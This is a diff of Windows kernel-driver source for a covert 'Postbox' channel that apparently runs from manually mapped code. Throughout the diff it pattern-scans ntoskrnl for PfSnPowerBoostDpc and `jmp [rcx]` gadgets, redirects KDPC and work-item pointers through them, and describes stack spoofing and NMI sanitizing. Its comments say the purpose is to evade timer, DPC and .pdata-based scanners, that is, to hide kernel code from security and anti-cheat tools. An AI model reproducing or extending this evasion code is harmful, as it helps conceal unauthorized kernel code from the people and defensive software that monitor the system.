@@ -49,24 +49,25 @@ struct PostboxWork
 static_assert(sizeof(PostboxWork) == 0x20, "WORK_QUEUE_ITEM layout changed");
 
 // T0+: detached work-item context. The WORK_QUEUE_ITEM lives in a normal
-// nonpaged pool block, not the state page. WorkerRoutine is an nt `jmp [rcx]`
-// thunk; [Context] is the mapped entry. The entry is populated only while the
-// item is queued and cleared again after the worker dequeues it.
+// nonpaged pool block, not the state page. The DPC routine is the real nt
+// PfSnPowerBoostDpc, which queues the item at DeferredContext+0x88; the item's
+// WorkerRoutine is an nt `jmp [rcx]` thunk and [Context] is the mapped entry.
+// The timer/DPC stay in the same block, after the work item.
 struct PostboxWorkContext
 {
     uint64_t Entry;                     // 0x00: nt work thunk target
-    PostboxWork Work;                   // 0x08: actual WORK_QUEUE_ITEM
-    uint64_t DpcEntry;                  // 0x28: nt DPC deref thunk target
-    PostboxTimer Timer;                 // 0x30: KTIMER, same pool block
-    PostboxDpc Dpc;                     // 0x70: KDPC, same pool block
+    uint8_t Pad0[0x80];                 // 0x08..0x87
+    PostboxWork QueueWork;              // 0x88: item queued by PfSnPowerBoostDpc
+    PostboxTimer Timer;                 // 0xA8: KTIMER, same pool block
+    PostboxDpc Dpc;                     // 0xE8: KDPC, same pool block
 };
-static_assert(offsetof(PostboxWorkContext, DpcEntry) == 0x28,
-              "work context DPC entry moved");
-static_assert(offsetof(PostboxWorkContext, Timer) == 0x30,
+static_assert(offsetof(PostboxWorkContext, QueueWork) == 0x88,
+              "work context queue item moved");
+static_assert(offsetof(PostboxWorkContext, Timer) == 0xA8,
               "work context timer moved");
-static_assert(offsetof(PostboxWorkContext, Dpc) == 0x70,
+static_assert(offsetof(PostboxWorkContext, Dpc) == 0xE8,
               "work context DPC moved");
-static_assert(sizeof(PostboxWorkContext) == 0xB0, "work context layout changed");
+static_assert(sizeof(PostboxWorkContext) == 0x128, "work context layout changed");
 
 using FnKeInitializeTimerEx = void (*)(PostboxTimer*, int32_t);
 using FnKeInitializeDpc = void (*)(PostboxDpc*, void (*)(void*, void*, void*, void*), void*);
@@ -498,15 +499,8 @@ static uint32_t PostboxPeriodMs = 4;
 static uint32_t PostboxIdleMs = 0;
 static uint32_t PostboxDeadTicks = 0;
 
-#ifdef POSTBOX_ONESHOT_TIMER
-// One-shot handshake state. PostboxTimerGen increments once per cancel; a DPC re-arm
-// requires the generation it entered under, so a stale instance from before a stop
-// cannot arm the next session's timer. PostboxDpcRefs counts in-flight DPC instances;
-// PostboxCancel quiesces on it before its final KeCancelTimer, so no re-arm decided
-// inside a DPC can outlive the stop that is freeing the state page.
-static uint32_t PostboxTimerGen = 0;
-static int32_t PostboxDpcRefs = 0;
-#endif
+// The nt DPC queues the work item directly; the worker re-arms the one-shot
+// timer after each poll, so there is no DPC-side re-arm or refcount handshake.
 
 #ifdef POSTBOX_NMI
 bool PostboxNmiInstall();
@@ -1505,11 +1499,11 @@ static uint64_t PostboxNmiFindShadowJumpGadget(address Nt, uint64_t NtSize)
 }
 
 // First `jmp qword ptr [rcx]` (FF 21) or `jmp qword ptr [rcx+0]` (FF 61 00)
-// A gadget is only accepted when its address is an exact function entry in
-// nt's exception directory. Mid-function `jmp [rcx]`/`jmp [rdx]` bytes are
-// valid opcodes but a strict .pdata/RtlLookupFunctionEntry validator flags
-// them. The test-only POSTBOX_ALLOW_MID_FUNCTION_GADGETS switch bypasses this
-// check for lab builds.
+// A gadget is accepted only when its address is covered by an nt exception
+// directory entry (BeginAddress <= Address < EndAddress). This build has no
+// exact function-entry `jmp [rcx]` thunk, but the covered mid-function thunk
+// has valid unwind coverage (RtlLookupFunctionEntry finds its function). The
+// test-only POSTBOX_ALLOW_MID_FUNCTION_GADGETS switch bypasses the check.
 struct PostboxRuntimeFunction
 {
     uint32_t BeginAddress;
@@ -1536,16 +1530,18 @@ static bool PostboxNtFunctionEntry(address Nt, uint64_t NtSize, uint64_t Address
         return false;
     const auto* Entries = (const PostboxRuntimeFunction*)
         ((const uint8_t*) (uintptr_t) Nt + Dir.VirtualAddress);
+    const uint32_t Count = Dir.Size / sizeof(PostboxRuntimeFunction);
     const uint32_t Want = (uint32_t) (Address - (uint64_t) (uintptr_t) Nt);
-    uint32_t Lo = 0, Hi = Dir.Size / sizeof(PostboxRuntimeFunction);
+    uint32_t Lo = 0, Hi = Count;
     while (Lo < Hi)
     {
         const uint32_t Mid = Lo + (Hi - Lo) / 2;
-        if (Entries[Mid].BeginAddress < Want) Lo = Mid + 1;
+        if (Entries[Mid].BeginAddress <= Want) Lo = Mid + 1;
         else Hi = Mid;
     }
-    return Lo < Dir.Size / sizeof(PostboxRuntimeFunction) &&
-           Entries[Lo].BeginAddress == Want;
+    if (Lo == 0) return false;
+    const PostboxRuntimeFunction& Entry = Entries[Lo - 1];
+    return Entry.BeginAddress <= Want && Want < Entry.EndAddress;
 #endif
 }
 
@@ -1580,26 +1576,41 @@ static uint64_t PostboxNmiFindWorkJumpGadget(address Nt, uint64_t NtSize)
 // At DPC entry RDX = DeferredContext; DeferredContext can point at a context
 // whose first qword is the mapped DPC routine, so the KDPC field holds a data
 // pointer rather than the mapped code address.
-static uint64_t PostboxNmiFindDpcDerefGadget(address Nt, uint64_t NtSize)
+// First tiny nt function that queues a WORK_QUEUE_ITEM at [DeferredContext+disp]
+// through ExQueueWorkItem. PfSnPowerBoostDpc is exactly:
+//   sub rsp,28h; lea rcx,[rdx+88h]; xor edx,edx; call ExQueueWorkItem;
+//   add rsp,28h; ret
+// Its DeferredRoutine is a real function entry, so the KDPC chain contains no
+// mapped code: the queued item's WorkerRoutine is the nt jmp-[rcx] thunk and
+// its Parameter is the pool context.
+static uint64_t PostboxNmiFindDpcQueueFunction(address Nt, uint64_t NtSize,
+                                               address ExQueue, uint32_t* Disp)
 {
+    if (Disp) *Disp = 0;
+    if (!Nt || !NtSize || !ExQueue) return 0;
     PostboxNmiSection Sections[16] = {};
     const uint32_t Count = PostboxNmiExecSections(Nt, NtSize, Sections, 16);
     for (uint32_t i = 0; i < Count; ++i)
     {
         const uint8_t* P = (const uint8_t*) (uintptr_t) Sections[i].Va;
-        for (uint64_t j = 0; j + 2 < Sections[i].Size; ++j)
-            if (P[j] == 0xFF && P[j + 1] == 0x22)
-            {
-                const uint64_t Gadget = Sections[i].Va + j;
-                if (PostboxNtFunctionEntry(Nt, NtSize, Gadget)) return Gadget;
-            }
-        for (uint64_t j = 0; j + 4 < Sections[i].Size; ++j)
-            if (P[j] == 0x48 && P[j + 1] == 0x8B && P[j + 2] == 0x02 &&
-                P[j + 3] == 0xFF && P[j + 4] == 0xE0)
-            {
-                const uint64_t Gadget = Sections[i].Va + j;
-                if (PostboxNtFunctionEntry(Nt, NtSize, Gadget)) return Gadget;
-            }
+        for (uint64_t j = 0; j + 23 <= Sections[i].Size; ++j)
+        {
+            if (P[j] != 0x48 || P[j+1] != 0x83 || P[j+2] != 0xEC || P[j+3] != 0x28) continue;
+            if (P[j+4] != 0x48 || P[j+5] != 0x8D || P[j+6] != 0x8A) continue;
+            const uint32_t D = (uint32_t) P[j+7] | ((uint32_t) P[j+8] << 8) |
+                               ((uint32_t) P[j+9] << 16) | ((uint32_t) P[j+10] << 24);
+            if (P[j+11] != 0x33 || P[j+12] != 0xD2 || P[j+13] != 0xE8) continue;
+            const int32_t Rel = (int32_t) ((uint32_t) P[j+14] | ((uint32_t) P[j+15] << 8) |
+                                           ((uint32_t) P[j+16] << 16) | ((uint32_t) P[j+17] << 24));
+            const uint64_t Call = (uint64_t) (Sections[i].Va + j + 18 + (int64_t) Rel);
+            if (Call != (uint64_t) ExQueue) continue;
+            if (P[j+18] != 0x48 || P[j+19] != 0x83 || P[j+20] != 0xC4 ||
+                P[j+21] != 0x28 || P[j+22] != 0xC3) continue;
+            const uint64_t Func = Sections[i].Va + j;
+            if (!PostboxNtFunctionEntry(Nt, NtSize, Func)) continue;
+            if (Disp) *Disp = D;
+            return Func;
+        }
     }
     return 0;
 }
@@ -2507,12 +2518,6 @@ static void PostboxFlushQueuedDpcs()
     ((FnKeFlushQueuedDpcs) g_KeFlushQueuedDpcs)();
 }
 
-static void PostboxQueueWorkItem(PostboxWork* Work, int32_t QueueType)
-{
-    // DPC context does not have the worker's r15 shadow top; keep this direct.
-    ((FnExQueueWorkItem) g_ExQueueWorkItem)(Work, QueueType);
-}
-
 static int32_t PostboxLookupProcess(void* ProcessId, void** Process)
 {
 #ifdef STACK_SPOOF
@@ -2863,26 +2868,8 @@ static bool PostboxStackProbeRun(void* MailboxProcess, address DataVa,
 static void PostboxCancel()
 {
     __atomic_store_n(&PostboxRunning, 0, __ATOMIC_RELEASE);
-#ifdef POSTBOX_ONESHOT_TIMER
-    // Generation first: every DPC that entered before this fails its equality check
-    // and no longer re-arms. A re-arm already decided is handled by the cancel +
-    // quiesce + final-cancel sequence below.
-    __atomic_fetch_add(&PostboxTimerGen, 1, __ATOMIC_SEQ_CST);
-#endif
     PostboxCancelTimer(PostboxStatePtr->Timer);
     PostboxFlushQueuedDpcs();
-#ifdef POSTBOX_ONESHOT_TIMER
-    // Quiesce: wait for every in-flight DPC instance to return before the final
-    // cancel, so a re-arm decided during the flush cannot outlive this stop. A DPC
-    // runs for microseconds at DISPATCH and never waits, so the spin is bounded and
-    // effectively instant.
-    for (uint32_t Quiesce = 0; Quiesce < 1000000; ++Quiesce)
-    {
-        if (__atomic_load_n(&PostboxDpcRefs, __ATOMIC_ACQUIRE) == 0) break;
-        __builtin_ia32_pause();
-    }
-    PostboxCancelTimer(PostboxStatePtr->Timer);
-#endif
 #ifdef NMI_SANITIZE
     PostboxNmiSanitizeStop(PostboxStatePtr);
 #endif
@@ -2893,7 +2880,7 @@ static void PostboxCancel()
 }
 
 // Re-arms the timer. PASSIVE_LEVEL (PostboxStart or the work routine) and, with
-// POSTBOX_ONESHOT_TIMER, DISPATCH_LEVEL (the DPC re-arm). Returns false when the timer
+// PASSIVE_LEVEL only (start and the work routine). Returns false when the timer
 // was not armed (running clear or KeSetCoalescableTimer returned a failure);
 // PostboxStart treats that as a failed start.
 //
@@ -2901,9 +2888,8 @@ static void PostboxCancel()
 // the period argument is 0, so _KTIMER.Period stays 0: the timer table carries no fixed
 // cadence to diff, and each fire's spacing carries rdtsc-derived jitter. OFF restores
 // the stock periodic arm.
-static bool PostboxArm(uint32_t PeriodMs, uint32_t ToleranceMs, bool FromDpc = false)
+static bool PostboxArm(uint32_t PeriodMs, uint32_t ToleranceMs)
 {
-    (void) FromDpc;   // only the one-shot DPC re-arm takes the direct path below
     if (!__atomic_load_n(&PostboxRunning, __ATOMIC_ACQUIRE)) return false;
     _LARGE_INTEGER Due{};
 #ifdef POSTBOX_ONESHOT_TIMER
@@ -2915,15 +2901,6 @@ static bool PostboxArm(uint32_t PeriodMs, uint32_t ToleranceMs, bool FromDpc = f
 #else
     Due.QuadPart = -((int64_t) PeriodMs * 10000);
     const uint32_t Period = PeriodMs;
-#endif
-#ifdef POSTBOX_ONESHOT_TIMER
-    if (FromDpc)
-    {
-        // DPC context does not have the worker's r15 shadow top; the timer set stays
-        // direct there, per PostboxQueueWorkItem.
-        return ((FnKeSetCoalescableTimer) g_KeSetCoalescableTimer)(
-            PostboxStatePtr->Timer, Due, Period, ToleranceMs, PostboxStatePtr->Dpc) == 0;
-    }
 #endif
     return PostboxSetCoalescableTimer(
         PostboxStatePtr->Timer, Due, Period, ToleranceMs, PostboxStatePtr->Dpc) == 0;
@@ -3274,55 +3251,10 @@ static void PostboxDeadTick()
     PostboxStartReaper();
 }
 
-// Runs at DISPATCH_LEVEL on the per-CPU DPC stack. It does no mailbox access: only the
-// in-flight exchange, the queue and, with POSTBOX_ONESHOT_TIMER, the DPC-side re-arm.
-// The mailbox work happens in PostboxWorkRoutine.
-static void PostboxDpcRoutine(void*, void*, void*, void*)
-{
-#ifdef POSTBOX_ONESHOT_TIMER
-    // Instance lifetime: the ref bracket makes every re-arm decision started in this
-    // instance visible to PostboxCancel (it quiesces on the refcount before its final
-    // cancel), and the entry generation rejects a stale instance from an earlier
-    // stop/start cycle.
-    const uint32_t EntryGen = __atomic_load_n(&PostboxTimerGen, __ATOMIC_SEQ_CST);
-    __atomic_add_fetch(&PostboxDpcRefs, 1, __ATOMIC_ACQ_REL);
-#endif
-    if (__atomic_load_n(&PostboxRunning, __ATOMIC_ACQUIRE))
-    {
-        PostboxState* S = PostboxStatePtr;
-        if (S && S->WorkCtx &&
-            __atomic_exchange_n(&PostboxInFlight, 1, __ATOMIC_ACQ_REL) == 0)
-        {
-            PostboxWorkContext* Ctx = S->WorkCtx;
-            Ctx->Entry = (uint64_t) (uintptr_t) &PostboxWorkEntry;
-            Ctx->Work.WorkerRoutine = S->WorkJump
-                ? (void*) (uintptr_t) S->WorkJump
-                : (void*) &PostboxWorkEntry;
-            Ctx->Work.Parameter = Ctx;
-            PostboxQueueWorkItem(&Ctx->Work, 1);   // DelayedWorkQueue
-        }
-    }
-#ifdef POSTBOX_ONESHOT_TIMER
-    // Re-arm only while running and unchanged since entry: a stop between entry and
-    // here (running clear, generation bumped) leaves the timer cancelled, and the
-    // final cancel after the quiesce removes anything re-armed before the generation
-    // was checked. FromDpc keeps the timer set direct at DISPATCH.
-    if (__atomic_load_n(&PostboxRunning, __ATOMIC_ACQUIRE) &&
-        __atomic_load_n(&PostboxTimerGen, __ATOMIC_SEQ_CST) == EntryGen)
-        (void) PostboxArm(PostboxPeriodMs,
-                          PostboxPeriodMs <= 8u ? 1u :
-                          (PostboxPeriodMs <= 100u ? 10u : 50u), true);
-    __atomic_sub_fetch(&PostboxDpcRefs, 1, __ATOMIC_ACQ_REL);
-#endif
-}
-
 #if defined(STACK_SPOOF) && defined(NMI_SANITIZE)
-// DPC entry spoof. Timer-table/DPC-object scanners read KDPC.DeferredRoutine;
-// point it at an nt `jmp rdx` or `jmp [rcx+0x20]` gadget and put the real
-// routine in DeferredContext. At DPC entry RDX = DeferredContext and RCX =
-// KDPC, so either gadget reaches the real routine while the dispatcher's
-// return address stays in nt. The routine ignores its arguments and reads
-// PostboxStatePtr.
+// DPC install. The KDPC points at the real nt PfSnPowerBoostDpc function, which
+// queues the work item at DeferredContext+0x88. The work item's WorkerRoutine is
+// a .pdata-covered nt jmp-[rcx] thunk and [Context] is the mapped work entry.
 static bool PostboxInstallDpcSpoof(PostboxState* S)
 {
     if (!S || !S->Dpc || !S->WorkCtx) return false;
@@ -3347,37 +3279,41 @@ static bool PostboxInstallDpcSpoof(PostboxState* S)
         PostboxStartFailure = 42;
         return false;
     }
-    // Both used gadgets must be exact function entries with .pdata coverage
-    // (or the test-only override). Refuse to start rather than leave a mapped
-    // routine or a mid-function target in KDPC/WORK_QUEUE_ITEM.
-    const uint64_t Deref = PostboxNmiFindDpcDerefGadget(Nt, NtSize);
-    if (!Deref)
+    // The DPC routine is PfSnPowerBoostDpc: a real nt function entry that
+    // queues the WORK_QUEUE_ITEM at DeferredContext+0x88. No mapped routine is
+    // reachable from KDPC. The work item's WorkerRoutine is a .pdata-covered nt
+    // jmp [rcx] thunk; [Context] holds the mapped work entry.
+    const address ExQueue = PostboxImportFrom(S, S->Imports.ExQueueWorkItem);
+    uint32_t QueueDisp = 0;
+    const uint64_t QueueFn = PostboxNmiFindDpcQueueFunction(Nt, NtSize, ExQueue, &QueueDisp);
+    if (!QueueFn)
     {
         PostboxStartFailure = 43;
-        print(ERROR("Postbox: no function-entry DPC deref gadget"));
+        print(ERROR("Postbox: no backed DPC work-queue function"));
         return false;
     }
-#ifndef POSTBOX_ALLOW_MAPPED_DPC_CONTEXT
-    // The only routine we can dispatch to is mapped PostboxDpcRoutine. Putting
-    // it behind DeferredContext -> DpcEntry is still a mapped pointer chain;
-    // fail the channel closed instead of installing it.
-    PostboxStartFailure = 45;
-    print(ERROR("Postbox: no backed DPC routine; failing closed"));
-    return false;
-#endif
-    S->WorkCtx->DpcEntry = (uint64_t) (uintptr_t) &PostboxDpcRoutine;
-    S->Dpc->DeferredRoutine = (void*) (uintptr_t) Deref;
-    S->Dpc->DeferredContext = (void*) &S->WorkCtx->DpcEntry;
-
+    if (QueueDisp != offsetof(PostboxWorkContext, QueueWork))
+    {
+        PostboxStartFailure = 45;
+        print(ERROR("Postbox: DPC work item offset changed (0x%x)"), QueueDisp);
+        return false;
+    }
     S->WorkJump = PostboxNmiFindWorkJumpGadget(Nt, NtSize);
     if (!S->WorkJump)
     {
         PostboxStartFailure = 44;
-        print(ERROR("Postbox: no function-entry work jump gadget"));
+        print(ERROR("Postbox: no .pdata-covered work jump thunk"));
         return false;
     }
-    print(INFO("Postbox: DPC entry spoofed (deref %p), work entry thunk %p"),
-          (void*) (uintptr_t) Deref, (void*) (uintptr_t) S->WorkJump);
+    S->WorkCtx->Entry = (uint64_t) (uintptr_t) &PostboxWorkEntry;
+    S->WorkCtx->QueueWork.List.Flink = nullptr;
+    S->WorkCtx->QueueWork.List.Blink = nullptr;
+    S->WorkCtx->QueueWork.WorkerRoutine = (void*) (uintptr_t) S->WorkJump;
+    S->WorkCtx->QueueWork.Parameter = S->WorkCtx;
+    S->Dpc->DeferredRoutine = (void*) (uintptr_t) QueueFn;
+    S->Dpc->DeferredContext = (void*) S->WorkCtx;
+    print(INFO("Postbox: DPC work queue %p (+0x%x), work entry thunk %p"),
+          (void*) (uintptr_t) QueueFn, QueueDisp, (void*) (uintptr_t) S->WorkJump);
     return true;
 }
 #endif
@@ -3447,16 +3383,15 @@ extern "C" void PostboxWorkRoutine(void*)
         PostboxPollSpoof();
     }
 
-    // The worker already loaded WorkerRoutine/Parameter and the nt work-entry
-    // thunk has consumed [Context]. Clear the mapped entry so the detached pool
-    // block holds no code pointer while the item is idle. The DPC repopulates it
-    // immediately before the next queue.
-    if (State && State->WorkCtx)
-    {
-        State->WorkCtx->Entry = 0;
-        State->WorkCtx->Work.WorkerRoutine = nullptr;
-        State->WorkCtx->Work.Parameter = nullptr;
-    }
+    // The nt DPC only queues the work item; the worker re-arms the one-shot
+    // timer after each poll. This runs at PASSIVE and before the spoof gate is
+    // cleared, so the timer set uses the shadow stack. A stop sets Running=0
+    // during the poll and skips the re-arm.
+    if (State && State->Timer &&
+        __atomic_load_n(&PostboxRunning, __ATOMIC_ACQUIRE))
+        (void) PostboxArm(PostboxPeriodMs,
+                          PostboxPeriodMs <= 8u ? 1u :
+                          (PostboxPeriodMs <= 100u ? 10u : 50u));
 #ifdef STACK_SPOOF
     // Leave the DPC and reaper paths on their direct-call branches.
     g_PostboxApiShadow = 0;
@@ -3820,7 +3755,7 @@ static void PostboxPollAttached(void* MailboxProcess)
         St.DpcDeferredContext = PostboxStatePtr->Dpc
             ? (uint64_t) (uintptr_t) PostboxStatePtr->Dpc->DeferredContext : 0;
         St.DpcEntry = PostboxStatePtr->WorkCtx
-            ? PostboxStatePtr->WorkCtx->DpcEntry : 0;
+            ? (uint64_t) (uintptr_t) PostboxStatePtr->WorkCtx->QueueWork.WorkerRoutine : 0;
         __builtin_memcpy(PostboxStatePtr->Stage, &St, sizeof(St));
         pb::SealResponseBody(PostboxStatePtr->Stage, sizeof(St),
                              KeyGuard.Keys, PostboxStatePtr->SessionId,
@@ -4290,8 +4225,6 @@ bool PostboxStart(const PostboxConfig* Config)
         }
         __builtin_memset(Ctx, 0, sizeof(*Ctx));
         Ctx->Entry = (uint64_t) (uintptr_t) &PostboxWorkEntry;
-        Ctx->Work.WorkerRoutine = (void*) &PostboxWorkEntry;
-        Ctx->Work.Parameter = Ctx;
         PostboxStatePtr->WorkCtx = Ctx;
         // The timer/DPC now live in the same KFWk block, so the timer table
         // points at pool, not at the unbacked state page. No new tag/block.
@@ -4300,7 +4233,9 @@ bool PostboxStart(const PostboxConfig* Config)
     }
 
     PostboxInitializeTimer(PostboxStatePtr->Timer, 0);   // NotificationTimer
-    PostboxInitializeDpc(PostboxStatePtr->Dpc, &PostboxDpcRoutine, nullptr);
+    // PostboxInstallDpcSpoof replaces these fields with the real nt DPC
+    // function and the pool context after it finds them.
+    PostboxInitializeDpc(PostboxStatePtr->Dpc, nullptr, nullptr);
 #if defined(STACK_SPOOF) && defined(NMI_SANITIZE)
     // Must run after KeInitializeDpc: that call overwrites DeferredRoutine and
     // DeferredContext. The install only rewrites those two fields; the timer is
